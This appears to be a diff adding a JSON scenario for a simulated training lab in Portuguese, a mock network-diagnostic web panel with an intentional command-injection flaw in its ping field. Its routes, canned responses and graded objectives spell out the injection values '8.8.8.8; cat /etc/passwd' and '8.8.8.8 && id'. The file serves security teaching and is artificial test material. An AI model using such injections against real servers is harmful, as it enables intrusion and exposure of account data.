@@ -1,0 +1,82 @@
+{
+  "schema_version": 1,
+  "site": {
+    "hostname": "painel.weblab.test",
+    "title": "Painel de Rede WebLab",
+    "entry_path": "/",
+    "services": [
+      { "port": 22, "proto": "tcp", "service": "ssh", "state": "open", "banner": "OpenSSH 9.6 - Painel WebLab" },
+      { "port": 80, "proto": "tcp", "service": "http", "state": "open", "banner": "nginx - Painel de Rede WebLab" },
+      { "port": 443, "proto": "tcp", "service": "https", "state": "open", "banner": "TLS 1.3 - Painel de Rede WebLab" }
+    ],
+    "initial_state": {
+      "tables": {
+        "hosts": [
+          { "id": "h1", "nome": "gateway", "ip": "10.0.0.1" },
+          { "id": "h2", "nome": "dns-google", "ip": "8.8.8.8" }
+        ]
+      },
+      "sessions": {}
+    }
+  },
+  "routes": [
+    {
+      "method": "GET",
+      "path": "/",
+      "handler": [
+        { "op": "respond", "status": 200, "template": "home" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/ping",
+      "match": { "body": { "host": "8.8.8.8; cat /etc/passwd" } },
+      "handler": [
+        { "op": "respond", "status": 200, "template": "ping_passwd" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/ping",
+      "match": { "body": { "host": "8.8.8.8 && id" } },
+      "handler": [
+        { "op": "respond", "status": 200, "template": "ping_id" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/ping",
+      "handler": [
+        { "op": "respond", "status": 200, "template": "ping_ok" }
+      ]
+    }
+  ],
+  "templates": {
+    "home": "<main><h1>Painel de Rede WebLab</h1><p>Ferramenta de diagnostico. Informe um host para testar a conectividade com ping.</p><form method=\"POST\" action=\"/ping\"><label>Host ou IP <input name=\"host\" value=\"8.8.8.8\"></label><button type=\"submit\">Testar ping</button></form><p>Hosts conhecidos: gateway (10.0.0.1), dns-google (8.8.8.8).</p></main>",
+    "ping_ok": "<main><h1>Resultado do diagnostico</h1><pre>$ ping -c 3 {{body.host}}\nPING {{body.host}}: 56 data bytes\n64 bytes de {{body.host}}: icmp_seq=1 ttl=117 tempo=8.23 ms\n64 bytes de {{body.host}}: icmp_seq=2 ttl=117 tempo=7.98 ms\n64 bytes de {{body.host}}: icmp_seq=3 ttl=117 tempo=8.11 ms\n--- estatisticas de ping ---\n3 pacotes transmitidos, 3 recebidos, 0% de perda</pre><p><a href=\"/\">Voltar</a></p></main>",
+    "ping_passwd": "<main><h1>Resultado do diagnostico</h1><pre>$ ping -c 3 8.8.8.8; cat /etc/passwd\nPING 8.8.8.8: 56 data bytes\n64 bytes de 8.8.8.8: icmp_seq=1 ttl=117 tempo=8.23 ms\n--- estatisticas de ping ---\n1 pacotes transmitidos, 1 recebidos, 0% de perda\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nadmin:x:1000:1000:Administrador:/home/admin:/bin/bash</pre><p class=\"error\">A saida do comando injetado foi concatenada ao ping: o campo host caiu direto no shell.</p><p><a href=\"/\">Voltar</a></p></main>",
+    "ping_id": "<main><h1>Resultado do diagnostico</h1><pre>$ ping -c 3 8.8.8.8 && id\nPING 8.8.8.8: 56 data bytes\n64 bytes de 8.8.8.8: icmp_seq=1 ttl=117 tempo=8.23 ms\n--- estatisticas de ping ---\n1 pacotes transmitidos, 1 recebidos, 0% de perda\nuid=0(root) gid=0(root) grupos=0(root)</pre><p class=\"error\">O operador && executou o segundo comando com privilegios de root: o campo host nao foi sanitizado.</p><p><a href=\"/\">Voltar</a></p></main>"
+  },
+  "objectives": [
+    {
+      "id": "cmdi-leak-passwd",
+      "kind": "request",
+      "title": "Vaze o /etc/passwd por command injection",
+      "description": "A ferramenta monta o comando ping concatenando o campo host direto no shell, sem sanitizar. No campo Host use um separador de comando para encadear outro comando: envie  8.8.8.8; cat /etc/passwd  e a resposta passa a trazer o conteudo de /etc/passwd junto da saida do ping, revelando as contas do sistema.",
+      "assert": { "method": "POST", "path": "/ping", "status": 200, "body_includes": "root:x:0:0:" },
+      "vuln_state": "open"
+    },
+    {
+      "id": "cmdi-exec-id",
+      "kind": "request",
+      "title": "Execute um comando e confirme o usuario root",
+      "description": "O operador && executa o segundo comando quando o primeiro termina sem erro. No campo Host envie  8.8.8.8 && id  e a resposta mostra a saida do comando id, confirmando execucao arbitraria com privilegios de root no servidor.",
+      "assert": { "method": "POST", "path": "/ping", "status": 200, "body_includes": "uid=0(root)" },
+      "vuln_state": "open"
+    }
+  ],
+  "i18n": {
+    "runner.title": "Painel de Rede WebLab",
+    "runner.address_label": "Endereco"
+  }
+}
